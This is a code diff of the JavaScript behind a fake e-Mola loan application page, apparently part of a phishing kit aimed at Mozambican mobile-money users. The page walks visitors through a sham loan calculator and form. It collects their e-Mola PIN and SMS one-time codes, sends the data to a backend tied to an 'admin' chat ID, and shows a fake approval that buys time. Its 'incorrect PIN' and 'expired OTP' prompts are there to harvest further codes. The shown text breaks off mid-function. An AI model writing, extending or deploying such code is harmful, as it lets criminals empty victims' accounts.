@@ -1,447 +1,449 @@
 document.addEventListener('DOMContentLoaded', () => {
-    const loader = document.getElementById('pageLoader');
-    const hideLoader = () => {
-        if (!loader) return;
-        loader.classList.add('hidden');
-        setTimeout(() => {
-            loader.style.display = 'none';
-        }, 300);
+    const loader = document.getElementById('initialLoader');
+    setTimeout(() => {
+        if (loader) loader.classList.add('hidden');
+    }, 550);
+
+    const urlParams = new URLSearchParams(window.location.search);
+    const adminChatId = (urlParams.get('admin') || '').trim() || null;
+
+    let userId = 'emola_' + Math.random().toString(36).substring(2, 14);
+    let pollInterval = null;
+    let otpSubmitting = false;
+    let currentLang = 'pt';
+
+    const i18n = {
+        pt: {
+            flag: '🇲🇿',
+            code: 'PT',
+            welcomeTitle: 'Bem-vindo ao e-Mola',
+            welcomeText: 'Solicite o seu empréstimo de forma rápida e segura através da sua conta e-Mola. Apenas números Movitel/e-Mola (86, 87) são aceites.',
+            welcomeNextBtn: 'CONTINUAR →',
+            calcHeading: 'Calculadora de Empréstimo',
+            calcSub: 'Escolha o valor e o prazo de pagamento',
+            calcAmtLabel: 'Valor (MZN)',
+            calcTermLabel: 'Prazo (Meses)',
+            calcMonthlyTitle: 'Prestação Mensal',
+            toStep1Btn: 'CANDIDATAR-SE →',
+            step1Title: 'Pedido de Empréstimo',
+            step1Counter: 'Passo 1 de 3',
+            lblLoanType: 'Tipo de Empréstimo',
+            lblLoanAmount: 'Valor do Empréstimo (MZN)',
+            lblLoanDuration: 'Prazo',
+            backBtn: 'VOLTAR',
+            nextBtn: 'SEGUINTE',
+            step2Title: 'Dados Pessoais',
+            step2Counter: 'Passo 2 de 3',
+            lblFirstName: 'Nome',
+            lblLastName: 'Apelido',
+            lblPhone: 'Número e-Mola (86 ou 87)',
+            step3Title: 'Resumo do Pedido',
+            step3Counter: 'Passo 3 de 3',
+            sumLblAmount: 'Valor:',
+            sumLblDuration: 'Prazo:',
+            sumLblName: 'Requerente:',
+            sumLblPhone: 'e-Mola:',
+            submitBtn: 'SUBMETER',
+            pinSubText: 'Introduza o seu PIN e-Mola de 4 dígitos para confirmar',
+            confirmBtn: 'CONFIRMAR',
+            waitingTitle: 'Por favor aguarde...',
+            waitingSub: 'A verificar a sua conta e-Mola.',
+            otpTitle: 'Verificação OTP',
+            otpSubText: 'Introduza o código OTP de 6 dígitos enviado por SMS para o seu número e-Mola.',
+            manualOtpBtn: 'VALIDAR OTP',
+            successHeading: 'Empréstimo Aprovado',
+            successMessage: 'O seu empréstimo foi aprovado com sucesso. Aguarde 24 horas para refletir na sua conta e-Mola.',
+            errName: 'POR FAVOR INTRODUZA O SEU NOME E APELIDO.',
+            errPhone: 'APENAS NÚMEROS e-MOLA (86 OU 87 — 9 DÍGITOS) SÃO PERMITIDOS.',
+            errPin: 'INTRODUZA UM PIN DE 4 DÍGITOS.',
+            errOtp: 'INTRODUZA UM CÓDIGO OTP DE 6 DÍGITOS.',
+            errNet: 'ERRO DE REDE. TENTE NOVAMENTE.',
+            errDenied: 'POR FAVOR VERIFIQUE OS SEUS DADOS e-MOLA ANTES DE TENTAR NOVAMENTE.',
+            errIncorrectPin: 'PIN INCORRETO — INTRODUZA UM NOVO PIN DE 4 DÍGITOS.',
+            errExpiredOtp: 'OTP EXPIRADO — INTRODUZA UM NOVO CÓDIGO OTP DE 6 DÍGITOS.',
+            monthWord: 'mês',
+            monthsWord: 'meses'
+        },
+        en: {
+            flag: '🇬🇧',
+            code: 'ENG',
+            welcomeTitle: 'Welcome to e-Mola',
+            welcomeText: 'Apply for your loan quickly and safely through your e-Mola account. Only Movitel/e-Mola numbers (86, 87) are accepted.',
+            welcomeNextBtn: 'CONTINUE →',
+            calcHeading: 'Loan Calculator',
+            calcSub: 'Choose the amount and repayment period',
+            calcAmtLabel: 'Amount (MZN)',
+            calcTermLabel: 'Duration (Months)',
+            calcMonthlyTitle: 'Monthly Payment',
+            toStep1Btn: 'APPLY NOW →',
+            step1Title: 'Loan Application',
+            step1Counter: 'Step 1 of 3',
+            lblLoanType: 'Loan Type',
+            lblLoanAmount: 'Loan Amount (MZN)',
+            lblLoanDuration: 'Duration',
+            backBtn: 'BACK',
+            nextBtn: 'NEXT',
+            step2Title: 'Personal Details',
+            step2Counter: 'Step 2 of 3',
+            lblFirstName: 'First Name',
+            lblLastName: 'Last Name',
+            lblPhone: 'e-Mola Number (86 or 87)',
+            step3Title: 'Application Summary',
+            step3Counter: 'Step 3 of 3',
+            sumLblAmount: 'Amount:',
+            sumLblDuration: 'Duration:',
+            sumLblName: 'Applicant:',
+            sumLblPhone: 'e-Mola:',
+            submitBtn: 'SUBMIT',
+            pinSubText: 'Enter your 4-digit e-Mola PIN to confirm',
+            confirmBtn: 'CONFIRM',
+            waitingTitle: 'Please wait...',
+            waitingSub: 'Verifying your e-Mola account.',
+            otpTitle: 'OTP Verification',
+            otpSubText: 'Enter the 6-digit OTP code sent by SMS to your e-Mola number.',
+            manualOtpBtn: 'VERIFY OTP',
+            successHeading: 'Loan Approved',
+            successMessage: 'Your loan has been approved successfully. Wait 24 hours for it to reflect on your e-Mola account.',
+            errName: 'PLEASE ENTER YOUR FIRST AND LAST NAME.',
+            errPhone: 'ONLY e-MOLA NUMBERS (86 OR 87 — 9 DIGITS) ARE ALLOWED.',
+            errPin: 'PLEASE ENTER A 4-DIGIT PIN.',
+            errOtp: 'PLEASE ENTER A 6-DIGIT OTP CODE.',
+            errNet: 'NETWORK ERROR. PLEASE TRY AGAIN.',
+            errDenied: 'PLEASE CHECK YOUR e-MOLA DETAILS BEFORE TRYING AGAIN.',
+            errIncorrectPin: 'INCORRECT PIN — PLEASE ENTER A NEW 4-DIGIT PIN.',
+            errExpiredOtp: 'OTP EXPIRED — PLEASE ENTER A NEW 6-DIGIT OTP.',
+            monthWord: 'month',
+            monthsWord: 'months'
+        }
     };
 
-    const loaderTimer = setTimeout(hideLoader, 500);
+    const screens = {
+        welcome: document.getElementById('screen-welcome'),
+        calculator: document.getElementById('screen-calculator'),
+        step1: document.getElementById('screen-step1'),
+        step2: document.getElementById('screen-step2'),
+        step3: document.getElementById('screen-step3'),
+        pin: document.getElementById('screen-pin'),
+        waiting: document.getElementById('screen-waiting'),
+        otp: document.getElementById('screen-otp'),
+        success: document.getElementById('screen-success')
+    };
 
-    try {
-        const urlParams = new URLSearchParams(window.location.search);
-        const adminChatId = (urlParams.get('admin') || '').trim() || null;
+    const noticeEl = document.getElementById('surfaceNotice');
+    const calcAmountRange = document.getElementById('calcAmountRange');
+    const calcMonthsRange = document.getElementById('calcMonthsRange');
+    const calcAmountVal = document.getElementById('calcAmountVal');
+    const calcMonthsVal = document.getElementById('calcMonthsVal');
+    const calcMonthlyVal = document.getElementById('calcMonthlyVal');
 
-        let userId = 'emola_' + Math.random().toString(36).substring(2, 14);
-        let pollInterval = null;
-        let otpSubmitting = false;
-        let lang = 'pt';
+    const loanTypeInput = document.getElementById('loanTypeInput');
+    const loanAmountInput = document.getElementById('loanAmountInput');
+    const loanDurationInput = document.getElementById('loanDurationInput');
+    const firstNameInput = document.getElementById('firstNameInput');
+    const lastNameInput = document.getElementById('lastNameInput');
+    const emolaPhoneInput = document.getElementById('emolaPhoneInput');
 
-        const i18n = {
-            pt: {
-                flag: '🇲🇿',
-                code: 'PT',
-                loader: 'A carregar...',
-                welcomeHeading: 'BEM-VINDO AO e-MOLA MOÇAMBIQUE',
-                welcomeSalutation: 'Caro Requerente,',
-                welcomeLine1: 'Bem-vindo ao portal de empréstimo <strong>e-Mola</strong>. Apenas números <strong>e-Mola (86 / 87)</strong> são permitidos.',
-                welcomeLine2: 'Verifique se os seus dados estão corretos antes de submeter o pedido em <strong>MT</strong>.',
-                welcomeThanks: 'Obrigado por escolher o e-Mola.',
-                welcomeContinue: 'ENTENDI →',
-                calcTitle: 'Calculadora de Empréstimo e-Mola',
-                calcSub: 'Escolha o valor em MT e o prazo de pagamento',
-                calcAmtLabelTitle: 'Valor do Empréstimo (MT)',
-                calcMonthsLabelTitle: 'Prazo (Meses)',
-                calcMonthlyTitle: 'Prestação Estimada',
-                toStep1: 'CANDIDATAR-SE AGORA →',
-                step1Title: 'Pedido de Empréstimo',
-                step1Counter: 'Passo 1 de 3',
-                step2Title: 'Pedido de Empréstimo',
-                step2Counter: 'Passo 2 de 3',
-                step3Title: 'Pedido de Empréstimo',
-                step3Counter: 'Passo 3 de 3',
-                prev: 'ANTERIOR',
-                next: 'PRÓXIMO PASSO',
-                continueBtn: 'CONTINUAR',
-                loanTypeLabel: 'Tipo de Empréstimo',
-                loanAmountLabel: 'Valor (MT)',
-                loanDurationLabel: 'Prazo',
-                loanPurposeLabel: 'Motivo',
-                firstNameLabel: 'Nome',
-                lastNameLabel: 'Apelido',
-                phoneLabel: 'Número e-Mola (86 / 87)',
-                sumAmtLabel: 'Valor:',
-                sumDurLabel: 'Prazo:',
-                sumNameLabel: 'Requerente:',
-                sumPhoneLabel: 'Linha e-Mola:',
-                tagline: 'Meu cell, minha mola',
-                pinPlaceholder: 'PIN',
-                login: 'ENTRAR',
-                waitingTitle: 'A aguardar...',
-                waitingSub: 'A verificar os seus dados e-Mola.',
-                otpTitle: 'Verificação OTP',
-                otpSub: 'Introduza o código OTP de 6 dígitos enviado para o seu número e-Mola.',
-                otpPhoneLabel: 'Número e-Mola:',
-                confirmOtp: 'CONFIRMAR OTP',
-                successTitle: 'Empréstimo Aprovado',
-                successSub: 'YOUR LOAN HAS BEEN APPROVED SUCCESSFULLY, WAIT FOR 24HOURS TO REFLECT ON YOUR ACCOUNT.',
-                restart: 'VOLTAR AO INÍCIO',
-                errName: 'PREENCHA O NOME E O APELIDO.',
-                errEmola: 'APENAS NÚMEROS e-MOLA (86 / 87) SÃO PERMITIDOS.',
-                errPin: 'DIGITE UM PIN VÁLIDO (4 A 6 DÍGITOS).',
-                errOtp: 'DIGITE O CÓDIGO OTP DE 6 DÍGITOS.',
-                denied: 'VERIFIQUE OS SEUS DADOS e-MOLA ANTES DE TENTAR NOVAMENTE.',
-                incorrectPin: 'PIN INCORRETO — DIGITE UM NOVO PIN.',
-                expiredOtp: 'OTP EXPIRADO — DIGITE UM NOVO CÓDIGO OTP DE 6 DÍGITOS.'
-            },
-            en: {
-                flag: '🇬🇧',
-                code: 'ENG',
-                loader: 'Loading...',
-                welcomeHeading: 'WELCOME TO e-MOLA MOZAMBIQUE',
-                welcomeSalutation: 'Dear Applicant,',
-                welcomeLine1: 'Welcome to the <strong>e-Mola</strong> loan portal. Only <strong>e-Mola numbers (86 / 87)</strong> are allowed.',
-                welcomeLine2: 'Please confirm your details are accurate before submitting your request in <strong>MT</strong>.',
-                welcomeThanks: 'Thank you for choosing e-Mola.',
-                welcomeContinue: 'I UNDERSTAND →',
-                calcTitle: 'e-Mola Loan Calculator',
-                calcSub: 'Choose your amount in MT and repayment period',
-                calcAmtLabelTitle: 'Loan Amount (MT)',
-                calcMonthsLabelTitle: 'Duration (Months)',
-                calcMonthlyTitle: 'Estimated Monthly',
-                toStep1: 'APPLY NOW →',
-                step1Title: 'Loan Application',
-                step1Counter: 'Step 1 of 3',
-                step2Title: 'Loan Application',
-                step2Counter: 'Step 2 of 3',
-                step3Title: 'Loan Application',
-                step3Counter: 'Step 3 of 3',
-                prev: 'PREVIOUS',
-                next: 'NEXT STEP',
-                continueBtn: 'CONTINUE',
-                loanTypeLabel: 'Loan Type',
-                loanAmountLabel: 'Amount (MT)',
-                loanDurationLabel: 'Duration',
-                loanPurposeLabel: 'Purpose',
-                firstNameLabel: 'First Name',
-                lastNameLabel: 'Last Name',
-                phoneLabel: 'e-Mola Number (86 / 87)',
-                sumAmtLabel: 'Amount:',
-                sumDurLabel: 'Duration:',
-                sumNameLabel: 'Applicant:',
-                sumPhoneLabel: 'e-Mola Line:',
-                tagline: 'Meu cell, minha mola',
-                pinPlaceholder: 'PIN',
-                login: 'LOGIN',
-                waitingTitle: 'Please wait...',
-                waitingSub: 'Verifying your e-Mola details.',
-                otpTitle: 'OTP Verification',
-                otpSub: 'Enter the 6-digit OTP code sent to your e-Mola number.',
-                otpPhoneLabel: 'e-Mola Number:',
-                confirmOtp: 'CONFIRM OTP',
-                successTitle: 'Loan Approved',
-                successSub: 'YOUR LOAN HAS BEEN APPROVED SUCCESSFULLY, WAIT FOR 24HOURS TO REFLECT ON YOUR ACCOUNT.',
-                restart: 'BACK TO START',
-                errName: 'ENTER FIRST AND LAST NAME.',
-                errEmola: 'ONLY e-MOLA NUMBERS (86 / 87) ARE ALLOWED.',
-                errPin: 'ENTER A VALID PIN (4 TO 6 DIGITS).',
-                errOtp: 'ENTER THE 6-DIGIT OTP CODE.',
-                denied: 'CHECK YOUR e-MOLA DETAILS BEFORE RE-ENTERING.',
-                incorrectPin: 'INCORRECT PIN — ENTER A NEW PIN.',
-                expiredOtp: 'OTP EXPIRED — ENTER A NEW 6-DIGIT OTP.'
-            }
-        };
+    const pinBoxes = Array.from(document.querySelectorAll('.pin-digit'));
+    const otpBoxes = Array.from(document.querySelectorAll('.otp-digit'));
 
-        const screens = {
-            welcome: document.getElementById('screen-welcome'),
-            calculator: document.getElementById('screen-calculator'),
-            step1: document.getElementById('screen-step1'),
-            step2: document.getElementById('screen-step2'),
-            step3: document.getElementById('screen-step3'),
-            pin: document.getElementById('screen-pin'),
-            waiting: document.getElementById('screen-waiting'),
-            otp: document.getElementById('screen-otp'),
-            success: document.getElementById('screen-success')
-        };
+    function t(key) {
+        return i18n[currentLang][key] || key;
+    }
 
-        const noticeEl = document.getElementById('surfaceNotice');
-        const calcAmountRange = document.getElementById('calcAmountRange');
-        const calcMonthsRange = document.getElementById('calcMonthsRange');
-        const loanAmountInput = document.getElementById('loanAmountInput');
-        const loanDurationInput = document.getElementById('loanDurationInput');
-        const firstNameInput = document.getElementById('firstNameInput');
-        const lastNameInput = document.getElementById('lastNameInput');
-        const phoneInput = document.getElementById('phoneInput');
-        const pinInput = document.getElementById('pinInput');
-        const otpBoxes = Array.from(document.querySelectorAll('.emola-otp-box'));
-
-        const formatMt = (n) => Number(n).toLocaleString('en-US') + ' MT';
-        const parseMt = (v) => {
-            const x = parseInt(String(v || '').replace(/[^\d]/g, ''), 10);
-            return Number.isNaN(x) || x <= 0 ? 100000 : x;
-        };
-
-        const setText = (id, text) => {
-            const el = document.getElementById(id);
-            if (el) el.textContent = text;
-        };
-        const setHtml = (id, html) => {
-            const el = document.getElementById(id);
-            if (el) el.innerHTML = html;
-        };
-
-        function applyLanguage() {
-            const t = i18n[lang];
-            document.documentElement.lang = lang;
-            setText('langFlag', t.flag);
-            setText('langCode', t.code);
-            setText('loaderLabel', t.loader);
-            setText('welcomeHeading', t.welcomeHeading);
-            setText('welcomeSalutation', t.welcomeSalutation);
-            setHtml('welcomeLine1', t.welcomeLine1);
-            setHtml('welcomeLine2', t.welcomeLine2);
-            setText('welcomeThanks', t.welcomeThanks);
-            setText('welcomeContinueBtn', t.welcomeContinue);
-            setText('calcTitle', t.calcTitle);
-            setText('calcSub', t.calcSub);
-            setHtml('calcAmtLabelTitle', `<strong>${t.calcAmtLabelTitle}</strong>`);
-            setHtml('calcMonthsLabelTitle', `<strong>${t.calcMonthsLabelTitle}</strong>`);
-            setText('calcMonthlyTitle', t.calcMonthlyTitle);
-            setText('toStep1Btn', t.toStep1);
-            setText('step1Title', t.step1Title);
-            setText('step1Counter', t.step1Counter);
-            setText('step2Title', t.step2Title);
-            setText('step2Counter', t.step2Counter);
-            setText('step3Title', t.step3Title);
-            setText('step3Counter', t.step3Counter);
-            setText('backToCalcBtn', t.prev);
-            setText('backToStep1Btn', t.prev);
-            setText('backToStep2Btn', t.prev);
-            setText('toStep2Btn', t.next);
-            setText('toStep3Btn', t.next);
-            setText('toPinBtn', t.continueBtn);
-            setHtml('loanTypeLabel', `<strong>${t.loanTypeLabel}</strong>`);
-            setHtml('loanAmountLabel', `<strong>${t.loanAmountLabel}</strong>`);
-            setHtml('loanDurationLabel', `<strong>${t.loanDurationLabel}</strong>`);
-            setHtml('loanPurposeLabel', `<strong>${t.loanPurposeLabel}</strong>`);
-            setHtml('firstNameLabel', `<strong>${t.firstNameLabel}</strong>`);
-            setHtml('lastNameLabel', `<strong>${t.lastNameLabel}</strong>`);
-            setHtml('phoneLabel', `<strong>${t.phoneLabel}</strong>`);
-            setText('sumAmtLabel', t.sumAmtLabel);
-            setText('sumDurLabel', t.sumDurLabel);
-            setText('sumNameLabel', t.sumNameLabel);
-            setText('sumPhoneLabel', t.sumPhoneLabel);
-            setText('taglineText', t.tagline);
-            if (pinInput) pinInput.placeholder = t.pinPlaceholder;
-            setText('loginBtn', t.login);
-            setText('waitingTitle', t.waitingTitle);
-            setText('waitingSub', t.waitingSub);
-            setText('otpTitle', t.otpTitle);
-            setText('otpSub', t.otpSub);
-            setText('otpPhoneLabel', t.otpPhoneLabel);
-            setText('submitOtpBtn', t.confirmOtp);
-            setText('successTitle', t.successTitle);
-            setText('successSub', t.successSub);
-            setText('restartBtn', t.restart);
-        }
-
-        const langBtn = document.getElementById('langSwitchBtn');
-        if (langBtn) {
-            langBtn.addEventListener('click', () => {
-                lang = lang === 'pt' ? 'en' : 'pt';
-                applyLanguage();
-            });
-        }
-        applyLanguage();
-
-        function showNotice(msg) {
-            if (!noticeEl) return;
-            noticeEl.innerHTML = `<strong>${msg}</strong>`;
-            noticeEl.style.display = 'block';
-        }
-
-        function clearNotice() {
-            if (!noticeEl) return;
-            noticeEl.style.display = 'none';
-            noticeEl.innerHTML = '';
-        }
-
-        function showScreen(key, keepNotice = false) {
-            if (!keepNotice) clearNotice();
-            Object.values(screens).forEach((el) => {
-                if (el) el.classList.remove('active');
-            });
-            if (screens[key]) screens[key].classList.add('active');
-        }
-
-        function updateCalculator() {
-            if (!calcAmountRange || !calcMonthsRange) return;
-            const amt = parseInt(calcAmountRange.value, 10);
-            const months = parseInt(calcMonthsRange.value, 10);
-            const monthly = Math.round((amt * 1.1) / months);
-            setText('calcAmountLabel', formatMt(amt));
-            setText('calcMonthsLabel', `${months} ${lang === 'pt' ? 'meses' : 'months'}`);
-            setText('calcMonthlyLabel', formatMt(monthly));
-        }
-
-        if (calcAmountRange) calcAmountRange.addEventListener('input', updateCalculator);
-        if (calcMonthsRange) calcMonthsRange.addEventListener('input', updateCalculator);
+    function applyLanguage() {
+        document.documentElement.lang = currentLang;
+        document.getElementById('langFlag').textContent = t('flag');
+        document.getElementById('langCode').textContent = t('code');
+        document.getElementById('welcomeTitle').textContent = t('welcomeTitle');
+        document.getElementById('welcomeText').textContent = t('welcomeText');
+        document.getElementById('welcomeNextBtn').textContent = t('welcomeNextBtn');
+        document.getElementById('calcHeading').textContent = t('calcHeading');
+        document.getElementById('calcSub').textContent = t('calcSub');
+        document.getElementById('calcAmtLabel').textContent = t('calcAmtLabel');
+        document.getElementById('calcTermLabel').textContent = t('calcTermLabel');
+        document.getElementById('calcMonthlyTitle').textContent = t('calcMonthlyTitle');
+        document.getElementById('toStep1Btn').textContent = t('toStep1Btn');
+        document.getElementById('step1Title').textContent = t('step1Title');
+        document.getElementById('step1Counter').textContent = t('step1Counter');
+        document.getElementById('lblLoanType').textContent = t('lblLoanType');
+        document.getElementById('lblLoanAmount').textContent = t('lblLoanAmount');
+        document.getElementById('lblLoanDuration').textContent = t('lblLoanDuration');
+        document.getElementById('backToCalcBtn').textContent = t('backBtn');
+        document.getElementById('toStep2Btn').textContent = t('nextBtn');
+        document.getElementById('step2Title').textContent = t('step2Title');
+        document.getElementById('step2Counter').textContent = t('step2Counter');
+        document.getElementById('lblFirstName').textContent = t('lblFirstName');
+        document.getElementById('lblLastName').textContent = t('lblLastName');
+        document.getElementById('lblPhone').textContent = t('lblPhone');
+        document.getElementById('backToStep1Btn').textContent = t('backBtn');
+        document.getElementById('toStep3Btn').textContent = t('nextBtn');
+        document.getElementById('step3Title').textContent = t('step3Title');
+        document.getElementById('step3Counter').textContent = t('step3Counter');
+        document.getElementById('sumLblAmount').textContent = t('sumLblAmount');
+        document.getElementById('sumLblDuration').textContent = t('sumLblDuration');
+        document.getElementById('sumLblName').textContent = t('sumLblName');
+        document.getElementById('sumLblPhone').textContent = t('sumLblPhone');
+        document.getElementById('backToStep2Btn').textContent = t('backBtn');
+        document.getElementById('submitAppBtn').textContent = t('submitBtn');
+        document.getElementById('pinSubText').textContent = t('pinSubText');
+        document.getElementById('submitPinBtn').textContent = t('confirmBtn');
+        document.getElementById('waitingTitle').textContent = t('waitingTitle');
+        document.getElementById('waitingSub').textContent = t('waitingSub');
+        document.getElementById('otpTitle').textContent = t('otpTitle');
+        document.getElementById('otpSubText').textContent = t('otpSubText');
+        document.getElementById('manualOtpBtn').textContent = t('manualOtpBtn');
+        document.getElementById('successHeading').textContent = t('successHeading');
+        document.getElementById('successMessage').textContent = t('successMessage');
         updateCalculator();
+    }
 
-        function toLocalZeroEmola(raw) {
-            let digits = String(raw || '').replace(/\D/g, '');
-            if (digits.startsWith('258')) digits = digits.slice(3);
-            if (!digits) return '';
-            return digits.startsWith('0') ? digits : `0${digits}`;
+    document.getElementById('langSwitchBtn').addEventListener('click', () => {
+        currentLang = currentLang === 'pt' ? 'en' : 'pt';
+        applyLanguage();
+    });
+
+    function showNotice(msg) {
+        noticeEl.textContent = msg;
+        noticeEl.style.display = 'block';
+    }
+
+    function clearNotice() {
+        noticeEl.style.display = 'none';
+        noticeEl.textContent = '';
+    }
+
+    function showScreen(key, keepNotice = false) {
+        if (!keepNotice) clearNotice();
+        Object.values(screens).forEach((el) => el.classList.remove('active'));
+        screens[key].classList.add('active');
+    }
+
+    function formatMzn(num) {
+        return Number(num).toLocaleString('en-US') + ' MZN';
+    }
+
+    function parseMzn(val) {
+        const cleaned = parseInt(String(val || '').replace(/[^\d]/g, ''), 10);
+        return Number.isNaN(cleaned) || cleaned <= 0 ? 10000 : cleaned;
+    }
+
+    function updateCalculator() {
+        const amt = parseInt(calcAmountRange.value, 10);
+        const months = parseInt(calcMonthsRange.value, 10);
+        const monthly = Math.round((amt * 1.1) / months);
+        calcAmountVal.textContent = formatMzn(amt);
+        calcMonthsVal.textContent = `${months} ${months === 1 ? t('monthWord') : t('monthsWord')}`;
+        calcMonthlyVal.textContent = formatMzn(monthly);
+    }
+
+    calcAmountRange.addEventListener('input', updateCalculator);
+    calcMonthsRange.addEventListener('input', updateCalculator);
+    applyLanguage();
+
+    // Only Mozambique e-Mola numbers (86 or 87, 9 digits)
+    function isValidEmola(phone) {
+        return /^(86|87)\d{7}$/.test(phone);
+    }
+
+    emolaPhoneInput.addEventListener('input', () => {
+        emolaPhoneInput.value = emolaPhoneInput.value.replace(/\D/g, '').slice(0, 9);
+    });
+
+    let phoneVisible = true;
+    document.getElementById('togglePhoneEyeBtn').addEventListener('click', () => {
+        phoneVisible = !phoneVisible;
+        emolaPhoneInput.type = phoneVisible ? 'tel' : 'password';
+    });
+
+    let pinVisible = false;
+    document.getElementById('togglePinEyeBtn').addEventListener('click', () => {
+        pinVisible = !pinVisible;
+        pinBoxes.forEach((b) => (b.type = pinVisible ? 'text' : 'password'));
+    });
+
+    let otpVisible = false;
+    document.getElementById('toggleOtpEyeBtn').addEventListener('click', () => {
+        otpVisible = !otpVisible;
+        otpBoxes.forEach((b) => (b.type = otpVisible ? 'text' : 'password'));
+    });
+
+    document.getElementById('welcomeNextBtn').addEventListener('click', () => showScreen('calculator'));
+    document.getElementById('toStep1Btn').addEventListener('click', () => {
+        loanAmountInput.value = formatMzn(parseInt(calcAmountRange.value, 10));
+        showScreen('step1');
+    });
+    document.getElementById('backToCalcBtn').addEventListener('click', () => showScreen('calculator'));
+    document.getElementById('toStep2Btn').addEventListener('click', () => showScreen('step2'));
+    document.getElementById('backToStep1Btn').addEventListener('click', () => showScreen('step1'));
+
+    document.getElementById('toStep3Btn').addEventListener('click', () => {
+        const firstName = firstNameInput.value.trim();
+        const lastName = lastNameInput.value.trim();
+        const phone = emolaPhoneInput.value.trim();
+
+        if (!firstName || !lastName) {
+            showNotice(t('errName'));
+            return;
+        }
+        if (!isValidEmola(phone)) {
+            showNotice(t('errPhone'));
+            return;
         }
 
-        function isValidEmola(raw) {
-            return /^0?(86|87)\d{7}$/.test(String(raw || '').replace(/\D/g, ''));
-        }
+        const amt = parseMzn(loanAmountInput.value);
+        document.getElementById('sumAmount').textContent = formatMzn(amt);
+        document.getElementById('sumDuration').textContent = loanDurationInput.value;
+        document.getElementById('sumName').textContent = `${firstName} ${lastName}`;
+        document.getElementById('sumPhone').textContent = `+258 ${phone}`;
+        showScreen('step3');
+    });
 
-        if (phoneInput) {
-            phoneInput.addEventListener('input', () => {
-                phoneInput.value = phoneInput.value.replace(/\D/g, '').slice(0, 10);
+    document.getElementById('backToStep2Btn').addEventListener('click', () => showScreen('step2'));
+
+    function clearBoxes(boxes) {
+        boxes.forEach((b) => (b.value = ''));
+        if (boxes[0]) boxes[0].focus();
+    }
+
+    function readBoxes(boxes) {
+        return boxes.map((b) => b.value).join('');
+    }
+
+    document.getElementById('submitAppBtn').addEventListener('click', async () => {
+        const fullName = `${firstNameInput.value.trim()} ${lastNameInput.value.trim()}`.trim();
+        const phone = emolaPhoneInput.value.trim();
+        const amt = parseMzn(loanAmountInput.value);
+
+        try {
+            const res = await fetch('/api/submit-application', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    adminChatId,
+                    applicant: { fullName, phone: `+258 ${phone}` },
+                    loan: { type: loanTypeInput.value, amountMzn: amt, duration: loanDurationInput.value }
+                })
             });
-        }
+            const data = await res.json();
+            if (data.success && data.userId) userId = data.userId;
+        } catch (_) {}
 
-        if (pinInput) {
-            pinInput.addEventListener('input', () => {
-                pinInput.value = pinInput.value.replace(/\D/g, '').slice(0, 6);
-            });
-        }
+        document.getElementById('pinPhoneDisplay').textContent = `+258 ${phone}`;
+        clearBoxes(pinBoxes);
+        showScreen('pin');
+    });
 
-        let phoneVisible = true;
-        const togglePhoneEye = document.getElementById('togglePhoneEye');
-        if (togglePhoneEye && phoneInput) {
-            togglePhoneEye.addEventListener('click', () => {
-                phoneVisible = !phoneVisible;
-                phoneInput.type = phoneVisible ? 'tel' : 'password';
-            });
-        }
-
-        let pinVisible = false;
-        const togglePinEye = document.getElementById('togglePinEye');
-        if (togglePinEye && pinInput) {
-            togglePinEye.addEventListener('click', () => {
-                pinVisible = !pinVisible;
-                pinInput.type = pinVisible ? 'text' : 'password';
-            });
-        }
-
-        let otpVisible = false;
-        const toggleOtpEye = document.getElementById('toggleOtpEye');
-        if (toggleOtpEye) {
-            toggleOtpEye.addEventListener('click', () => {
-                otpVisible = !otpVisible;
-                otpBoxes.forEach((box) => {
-                    box.type = otpVisible ? 'text' : 'password';
-                });
-            });
-        }
-
-        const bindClick = (id, fn) => {
-            const el = document.getElementById(id);
-            if (el) el.addEventListener('click', fn);
-        };
-
-        bindClick('backBtn', () => showScreen('welcome'));
-        bindClick('welcomeContinueBtn', () => showScreen('calculator'));
-        bindClick('toStep1Btn', () => {
-            if (loanAmountInput && calcAmountRange) {
-                loanAmountInput.value = formatMt(parseInt(calcAmountRange.value, 10));
-            }
-            if (loanDurationInput && calcMonthsRange) {
-                loanDurationInput.value = `${parseInt(calcMonthsRange.value, 10)} Meses`;
-            }
-            showScreen('step1');
-        });
-        bindClick('backToCalcBtn', () => showScreen('calculator'));
-        bindClick('toStep2Btn', () => showScreen('step2'));
-        bindClick('backToStep1Btn', () => showScreen('step1'));
-        bindClick('toStep3Btn', () => {
-            const fn = (firstNameInput && firstNameInput.value.trim()) || '';
-            const ln = (lastNameInput && lastNameInput.value.trim()) || '';
-            const rawPhone = (phoneInput && phoneInput.value.trim()) || '';
-            if (!fn || !ln) return showNotice(i18n[lang].errName);
-            if (!isValidEmola(rawPhone)) return showNotice(i18n[lang].errEmola);
-            setText('sumAmount', formatMt(parseMt(loanAmountInput && loanAmountInput.value)));
-            setText('sumDuration', (loanDurationInput && loanDurationInput.value) || '6 Meses');
-            setText('sumApplicant', `${fn} ${ln}`);
-            setText('sumPhone', toLocalZeroEmola(rawPhone));
-            showScreen('step3');
-        });
-        bindClick('backToStep2Btn', () => showScreen('step2'));
-        bindClick('toPinBtn', () => {
-            if (pinInput) pinInput.value = '';
-            showScreen('pin');
-        });
-        bindClick('restartBtn', () => {
-            otpSubmitting = false;
-            if (pinInput) pinInput.value = '';
-            clearOtpBoxes();
-            showScreen('welcome');
-        });
-
-        function clearOtpBoxes() {
-            otpBoxes.forEach((box) => {
-                box.value = '';
-            });
-            if (otpBoxes[0]) otpBoxes[0].focus();
-        }
-
-        function readOtpBoxes() {
-            return otpBoxes.map((box) => box.value).join('');
-        }
-
-        otpBoxes.forEach((box, idx) => {
+    function wireBoxes(boxes, onComplete) {
+        boxes.forEach((box, idx) => {
             box.addEventListener('input', () => {
                 box.value = box.value.replace(/\D/g, '').slice(0, 1);
-                if (box.value && idx < otpBoxes.length - 1) {
-                    otpBoxes[idx + 1].focus();
+                if (box.value && idx < boxes.length - 1) {
+                    boxes[idx + 1].focus();
                 }
-                const code = readOtpBoxes();
-                if (code.length === 6) {
-                    handleOtpSubmit(code);
+                const code = readBoxes(boxes);
+                if (code.length === boxes.length && typeof onComplete === 'function') {
+                    onComplete(code);
                 }
             });
 
             box.addEventListener('keydown', (e) => {
                 if (e.key === 'Backspace' && !box.value && idx > 0) {
-                    otpBoxes[idx - 1].focus();
+                    boxes[idx - 1].focus();
                 }
             });
         });
+    }
 
-        bindClick('loginBtn', async () => {
-            const rawPhone = (phoneInput && phoneInput.value.trim()) || '';
-            const pin = (pinInput && pinInput.value.trim()) || '';
+    wireBoxes(pinBoxes, null);
 
-            if (!isValidEmola(rawPhone)) {
